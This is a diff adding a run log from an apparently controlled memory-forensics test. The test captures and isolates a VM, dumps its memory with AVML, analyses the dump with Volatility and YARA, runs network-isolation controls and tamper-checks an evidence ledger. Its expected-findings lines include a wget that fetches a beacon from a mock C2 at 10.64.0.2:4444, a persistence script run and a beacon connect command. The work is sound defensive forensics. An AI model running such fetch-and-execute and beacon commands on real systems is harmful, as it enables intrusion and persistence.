@@ -1,0 +1,88 @@
+# results/boxd/hour0.log — P0 end-to-end on twin-a (HOME-324), 2026-12-29T22:00:50Z
+# Host: twin-a (boxd 16 vCPU / 32 GiB, fra, shared), Ubuntu 24.04.5, kernel 6.18.0-boxd6, stock virtax 0.1.26
+# Controlled scenario — benign beacon + mock C2 + DVWA pinned by digest; no real malware, no real C2.
+
+================================================================================
+A. ENVIRONMENT + PREFLIGHT (twin-a)
+================================================================================
+uname: Linux twin-a 6.18.0-boxd6 #1 SMP PREEMPT_DYNAMIC Thu Dec 24 23:03:15 UTC 2026 x86_64 x86_64 x86_64 GNU/Linux
+cpu: model name	: AMD EPYC
+vx: vx 0.1.26, built from e16fa162809ef631bdc10aac1d9501f014ade150.
+vx node list:
+NAME      KIND     ARCHITECTURE  ADDRESS         MEMBERSHIP  PLACEMENT  HEALTH  BUILD             RULES
+ctl-0     control  x86-64        10.255.255.251                                 8879778c328afbbf  5-14
+worker-0  worker   x86-64        10.255.255.249  serving     included   alive   8879778c328afbbf  5-14
+vx cluster pool:
+VOLUME  SIZE    USED  HANDED  FREE    WORKERS
+local   48 GiB  0 B   48 GiB  48 GiB  worker-0 0 B of 48 GiB
+Kept for new disks, points and memory: 12 GiB.
+df -h /:
+Filesystem      Size  Used Avail Use% Mounted on
+/dev/vda         98G   40G   54G  43% /
+60 s steal probe: 0.02% (logs/steal.log)
+victim image (pinned): vulnerables/web-dvwa@sha256:dae203fe11646a86937bf04db0079adef295f426da68a92b40e3b181f337daa7 (Juice Shop latest is shell-less: no /bin/sh; swapped to DVWA per scenario/vuln_app/README.md fallback)
+benign beacon: bin/beacon sha256=aefdf83c77c34a1ea43f5f24cd23802e1f39059119268278716d8979a4252f03 bytes=985232 (static x86-64, gcc -static)
+AVML: sha256=e75597dcdcaaa8475fdc61643effb050f72aaa9cff677c7271386a9781bf4460 version=0.21.0
+OCI ISF: file=6.18.66.json sha256=2cb4b7d0e9be609985057094887ae8d023511ba42c6e8edbedc1c9d430130d52
+YARA rules: file=twin_beacon.yar sha256=76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0
+Volatility: 2.28.2 (OCI LA57 path via vol5.py 5-level patch; analysis ran on the boxd host twin-a)
+
+================================================================================
+B. STAGES (capture -> fork -> acquire -> analyze)
+================================================================================
+case: p0-1229215503-279870  ledger: /home/boxd/twin-cases/p0-1229215503-279870/ledger.jsonl
+capture: machine=mch_360a72b985ef881a6878 point=pnt_372464d4a2409b82fbdc capture_pause_ms=5 point_ready_ms=1374 point_wait_call_ms=1368 pinned_wait_ms=7375
+  marker: token=TWINPROV_4412e0d5ac93ddfa090c7a43536571c1 pid=398 file=/dev/shm/twin-provenance-TWINPROV_4412e0d5ac93ddfa090c7a43536571c1 readback_ok=true
+  #2966 guard: one_marked_machine_per_worker=true running_machines=2 other_marked_running=[] held_guard={"checked": true, "machines": 2, "path": "/var/lib/virtax/worker/held.json", "region_collisions": 0, "target_regions": 1, "target_unsure": false} host_module_reloads=0
+  event_anchor: {"events_seen": 6, "first_at": 1265, "last_at": 1281, "last_what": "changed", "source": "vx cluster events --json"}
+fork acq-1: twin=mch_d23ead9aea4e9997a9a8 point=pnt_372464d4a2409b82fbdc network=p0-iso-1229215503-279870 (net_1e92cfbb473bdb2b73c8) egress=eth0=none address=10.64.0.4 start_latency_ms=127 disk_copy_ms=8
+  isolation_checks: {"dns_example_com": "FAIL", "local_service": "OK HTTP/1.1 200 OK", "peer_10.64.0.2:4444": "FAIL", "peer_10.64.0.3:80": "FAIL", "tcp_1.1.1.1:443": "FAIL", "tcp_1.1.1.1:80": "FAIL"}
+  event_anchor: {"events_seen": 4, "first_at": 1284, "last_at": 1288, "last_what": "changed", "source": "vx cluster events --json"}
+acquire: fork=mch_d23ead9aea4e9997a9a8 tool=avml 0.21.0 source=/proc/kcore started=2026-12-29T21:57:12Z ended=2026-12-29T21:57:44Z wall_ms=31759 copyout_ms=5442 upload_ms=176
+  dump: size_bytes=2147086368 sha256_in_fork=68b4c6c2f24dfe0683502b7765d03838e34fa57200555fbef2ec5666af1021a8 sha256_out_of_fork=68b4c6c2f24dfe0683502b7765d03838e34fa57200555fbef2ec5666af1021a8 hash_match=true
+  guest: proc_version=Linux version 6.18.66 (virtax@virtax) (gcc (Ubuntu 13.3.0-6ubuntu2~24.04.1) 13.3.0, GNU ld (GNU Binutils for Ubuntu) 2.42) #1 SMP PREEMPT_DYNAMIC Mon Nov 30 11:54:05 UTC 2026 la57_flag=true la57_lines=2
+  provenance: marker_token=TWINPROV_4412e0d5ac93ddfa090c7a43536571c1 marker_occurrences=43 other_markers_checked=0 other_marker_occurrences=0 provenance_marker_ok=true
+  note: AVML dumps are LiME images of non-zero physical ranges (zero 16 MiB blocks elided) — not a full 2 GiB RAM image.
+analyze: path=oci-la57 analyst=twin-a wall_ms=71122 peak_rss_kb=2111404 output_sha256=0711eb0fafe49d3384d07007cede2df42c56d4efe52e573267983c2247cbec19 banner_match=true
+  banner: 0x54e000a0	Linux version 6.18.66 (virtax@virtax) (gcc (Ubuntu 13.3.0-6ubuntu2~24.04.1) 13.3.0, GNU ld (GNU Binutils for Ubuntu) 2.42) #1 SMP PREEMPT_DYNAMIC Mon Nov 30 11:54:05 UTC 2026
+  findings: pslist_match=true bash_match=true sockstat_match=true malfind_expected=empty malfind_rows=0 yara_rule_hits=1 yara_string_hits=137 yara_rules=['Twin_Benign_Beacon_Strings'] ground_truth_match=true
+  pslist_expect=['/opt/beacon/beacon', 'apache2'] pslist_rows=79
+  bash_expect=['wget -qO /tmp/beacon http://10.64.0.2:4444/beacon', 'bash /tmp/persistence.sh', '/opt/beacon/beacon --host 10.64.0.2 --port 4444'] bash_rows=7
+  sockstat_expect=['SYN_SENT', '10.64.0.2', '4444'] sockstat_rows=99
+  yara: rule_hits=1 string_hits=137 wall_ms=3095 max_rss_kb=2111404 output_sha256=d53166d5aec474372bb5ec72af38e7913edb04c84b1861543ae62ae5dcaea25a
+  plugin results:
+  banners          rc=0 wall_ms=12991 max_rss_kb=432492 rows=6 sha256=04d2833f0d4d74614d5cc71d3fe006504881d766f7a93bbf2d1cb268b32bbf6a
+  linux.pslist     rc=0 wall_ms=5610 max_rss_kb=686764 rows=79 sha256=ba2b1f8b4ad0598b1670ce15ac10b4b175604da87b30dfe69aff7aca814f80b1
+  linux.psaux      rc=0 wall_ms=5209 max_rss_kb=686632 rows=79 sha256=38aab76070ef5b1ca37df0521b0022e6fa0ba31718107616e6c091e684f099fb
+  linux.bash       rc=0 wall_ms=5357 max_rss_kb=686724 rows=7 sha256=05426671da2a766ccf30089608d754b7cffe081d4f0fc38c04370e6af5f167e5
+  linux.sockstat   rc=0 wall_ms=17886 max_rss_kb=1023992 rows=99 sha256=5c19345f9eda0de0fbc144c45358336a60e6a99266f4f3f58b00b1901b373be2
+  linux.malfind    rc=0 wall_ms=20967 max_rss_kb=1023940 rows=0 sha256=d131e9a444c41ed21dc83831ce93411eb6ce22582fa47a29a34f07b17e996b72
+
+================================================================================
+C. CONTROLS (negative-control forks + same-network probe + original untouched + guard refusal)
+================================================================================
+open-1: twin=mch_84c8ac70cf3794986875 network=p0-open-1229215503-279870 egress=eth0=all start_latency_ms=126 iso={"dns_example_com": "OK 2606:4700:10::ac42:93f3 example.com", "local_service": "OK HTTP/1.1 200 OK", "peer_10.64.0.2:4444": "OK", "peer_10.64.0.3:80": "FAIL", "tcp_1.1.1.1:443": "OK", "tcp_1.1.1.1:80": "OK"}
+r1b: twin=mch_7c3ab76951ce3e6628c0 network=p0-open-1229215503-279870 egress=eth0=none start_latency_ms=90 iso={"dns_example_com": "FAIL", "local_service": "OK HTTP/1.1 200 OK", "peer_10.64.0.2:4444": "OK", "peer_10.64.0.3:80": "FAIL", "tcp_1.1.1.1:443": "FAIL", "tcp_1.1.1.1:80": "FAIL"}
+mock C2 log lines=35427 (see logs/mock-c2-log.jsonl)
+original untouched: HTTP 200=True, marker file=True, machine get saved in victim-after.json
+#2966 guard negative test: marker-check on mock-C2 dump sha256=f9a631134b4300121ec83bf5bd0c569d92a39eafae29b350a7059fec98ef5a3f -> provenance_marker_ok=false target_occurrences=0 other_checked=0 (exit 5)
+
+================================================================================
+D. LEDGER, CHECKPOINT, OFFLINE VERIFY + TAMPER TEST
+================================================================================
+ledger entries: 7 head=8f4d7c4a0fc903b290d28f98d2be5ff06e188c9ee78b8c44a04a188f6d39f89f merkle_root=f2a67a71011e6d04f82fb84bf76dc6f2c2a11c1f83c32f3043463ee57943fa0c
+checkpoint: tree_size=7 head_seq=6 root=f2a67a71011e6d04f82fb84bf76dc6f2c2a11c1f83c32f3043463ee57943fa0c head=8f4d7c4a0fc903b290d28f98d2be5ff06e188c9ee78b8c44a04a188f6d39f89f sig=786cdbfd5d7af0a7e8f95d20a07a3205…
+verify clean: VERIFIED case=p0-1229215503-279870 entries=7 head=8f4d7c4a0fc903b290d28f98d2be5ff06e188c9ee78b8c44a04a188f6d39f89f merkle_root=f2a67a71011e6d04f82fb84bf76dc6f2c2a11c1f83c32f3043463ee57943fa0c checkpoint_tree_size=7 key_fp=fa5f329524d6e455
+tamper: modified acquisition payload sha256_out_of_fork -> verify failed at line=4 seq=3 code=payload_hash_mismatch message=payload was modified after sealing (recomputed c76d015dc3a054797edf125599cb386c94e03b061373e34ae8f58c4c949eb49b != recorded b4302c2cd0ac6f4e1cec87d11d0081f5f9433017aad5cc2abbe95b11e033f37a)
+truncation: removed last ledger line -> verify failed code=tail_truncation message=tail truncation: ledger has 6 entries (last seq 5), checkpoint commits to 7 entries (missing seq 6..6)
+tamper test meta: {"tampered_line": 4, "tampered_seq": 3}
+
+================================================================================
+E. CLEANUP STATE (vx after removing machines/point/networks)
+================================================================================
+No machines.
+No points.
+No disks.
+VOLUME  SIZE    USED  HANDED  FREE    WORKERS
+local   48 GiB  0 B   48 GiB  48 GiB  worker-0 0 B of 48 GiB
+Kept for new disks, points and memory: 12 GiB.
